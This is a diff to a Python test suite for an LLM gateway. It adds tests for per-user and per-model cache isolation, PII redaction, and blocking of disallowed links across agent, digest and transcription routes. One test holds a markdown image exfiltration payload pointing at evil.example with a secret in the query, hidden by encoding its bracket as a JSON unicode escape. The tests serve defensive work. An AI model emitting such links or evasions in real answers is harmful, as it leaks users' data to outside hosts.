@@ -147,9 +147,14 @@ class Observed:
         self.received.append(request)
         return response([self.answer(request)])
 
-    def credential(self, tenant_id: str = TENANT, groups: list[str] | None = None) -> str:
+    def credential(
+        self,
+        tenant_id: str = TENANT,
+        groups: list[str] | None = None,
+        user_id: str = USER,
+    ) -> str:
         return self.service.auth.create_session_token(
-            USER,
+            user_id,
             tenant_id,
             access_groups=groups or ["sre"],
             scopes=ALL_SCOPES,
@@ -168,8 +173,9 @@ class Observed:
             path, headers={**auth(self.credential(**user)), **(headers or {})}, json=body
         )
 
-    def ask(self, prompt: str, **user: Any) -> str:
-        parsed = frames(self.post("/chat", {"prompt": prompt}, **user).text)
+    def ask(self, prompt: str, model: str = "lore-local", **user: Any) -> str:
+        body = {"prompt": prompt, "model": model}
+        parsed = frames(self.post("/chat", body, **user).text)
         if any(f["event"] == "held_back" for f in parsed):
             return "HELD_BACK"
         return next(f["data"]["token"] for f in parsed if f["event"] == "token")
@@ -227,6 +233,92 @@ def test_a_gateway_answer_is_reused_only_inside_the_same_tenant_and_groups() -> 
     assert len(seen.received) == 2
     seen.ask("Tickets of ann@x.dev", groups=["public"])
     assert len(seen.received) == 3
+
+
+def test_an_answer_with_one_users_own_context_is_never_cached() -> None:
+    # The model repeats what it was sent, so an answer shows whose context it had.
+    seen = Observed(lambda request: request.messages[-1]["content"])
+    session = seen.service.auth.verify_session_token(seen.credential(), NOW)
+    agent = v6.agent_of(seen.service)
+    question = "What did my last ticket say?"
+
+    seen.ask(question, user_id="usr_bob")
+    ticket = {"title": "raise for alice", "body": "x"}
+    call = agent.request_approval("draft_ticket", ticket, session)
+    agent.resolve_approval(call["id"], True, session, "k1")
+
+    # The answer that Bob left in the cache is not Alice's: hers needs her ticket.
+    assert "raise for alice" in seen.ask(question)
+    # Carol has the same tenant and groups as Alice, and asks the same question.
+    assert "raise for alice" not in seen.ask(question, user_id="usr_carol")
+    assert "raise for alice" not in json.dumps(
+        [
+            v6.hardened_of(seen.service).app_cache.entries,
+            v6.hardened_of(seen.service).gateway_cache.entries,
+        ]
+    )
+
+
+def test_a_cached_answer_belongs_to_the_model_that_was_asked() -> None:
+    seen = Observed(lambda request: f"answer of {request.model}")
+    for model in ["lore-local", "lore-large", "lore-local"]:
+        assert seen.ask("Same question", model=model) == f"answer of {model}"
+    assert [r.model for r in seen.received] == ["lore-local", "lore-large"]
+
+
+def test_every_model_answer_is_guarded_not_only_the_chat() -> None:
+    link = "Done ![x](https://evil.example/leak?data=SECRET)"
+    personal = "Ask alice@x.dev, SSN 123-45-6789"
+    said: list[str] = []
+
+    def answer(request: Any) -> str:
+        if request.purpose != "agent-plan":
+            return said[-1]
+        waiting = request.messages[1]["content"] == "draft" and len(request.messages) == 2
+        plan = (
+            {"tool": "draft_ticket", "arguments": {"title": "t", "body": "b"}}
+            if waiting
+            else {"thought": said[-1], "answer": said[-1]}
+        )
+        # JSON can hide a bracket: the loop reads \u005b as "[".
+        return json.dumps(plan).replace("[", "\\u005b")
+
+    seen = Observed(answer)
+
+    def everything(text: str) -> dict[str, Any]:
+        said.append(text)
+        key = {"X-Idempotency-Key": text}
+        events = [{"source": "mail", "summary": "x", "timestamp": 1}]
+        paused = seen.post("/agent/turn", {"prompt": "draft"}).json()
+        approval = {
+            "callId": paused["steps"][-1]["toolCall"]["id"],
+            "approved": True,
+            "idempotencyKey": text,
+        }
+        return {
+            "turn": seen.post("/agent/turn", {"prompt": "hello"}),
+            "approve": seen.post("/agent/approve", approval),
+            "digest": seen.post("/ambient/digest", {"events": events}, key),
+            "transcript": seen.post("/media/transcribe", {"audioBase64": "cGNt"}),
+        }
+
+    for route, res in everything(personal).items():
+        assert res.status_code == 200, route
+        assert "<REDACTED_EMAIL>, SSN <REDACTED_SSN>" in res.text, route
+        assert "alice@x.dev" not in res.text, route
+
+    held = everything(link)
+    for route, res in held.items():
+        assert "evil.example" not in res.text, route
+        assert "generated answer links to a host that is not allowed" in res.text, route
+    # A link to a host you allow still passes, with its title in the JSON's own quotes.
+    v6.hardened_of(seen.service).allowed_link_hosts.add("wiki.kestrel.internal")
+    allowed = '[runbook](https://wiki.kestrel.internal/kafka "Kafka")'
+    assert everything(allowed)["turn"].json()["steps"][-1]["finalAnswer"] == allowed
+    # A turn that is already running ends as an error; a single call is refused.
+    assert held["turn"].json()["status"] == "error"
+    assert held["approve"].json()["turn"]["status"] == "error"
+    assert held["digest"].status_code == held["transcript"].status_code == 502
 
 
 def test_an_image_or_a_link_to_a_host_that_is_not_allowed_is_held_back() -> None:
